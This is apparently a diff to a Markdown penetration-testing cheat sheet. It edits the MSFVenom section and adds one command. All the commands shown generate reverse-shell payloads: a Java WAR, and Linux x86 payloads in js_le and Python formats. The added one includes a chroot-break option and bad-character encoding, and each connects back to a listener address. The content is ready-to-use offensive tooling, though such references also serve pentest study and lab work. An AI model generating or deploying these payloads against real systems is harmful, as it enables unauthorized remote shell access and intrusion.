@@ -276,7 +276,6 @@ nano/vi the file and copy paste in.
 ### * MSFVenom
 ***
 
-
 ##### Java
 
 `msfvenom -p java/shell_reverse_tcp LHOST=10.1.1.1 LPORT=4444 -f war > test.war`
@@ -288,6 +287,8 @@ nano/vi the file and copy paste in.
 ##### Linux x86
 
 `msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.10.10.10 LPORT=443 EXITFUNC=process -f js_le`
+
+`msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.11.0.169 LPORT=443 CMD=/bin/sh PrependChrootBreak=true --smallest -f python -v payload -b '\x09\x0a\x0b\x0c\x0d\x20\xff'`    
 
 ### * Mail Servers
 ***
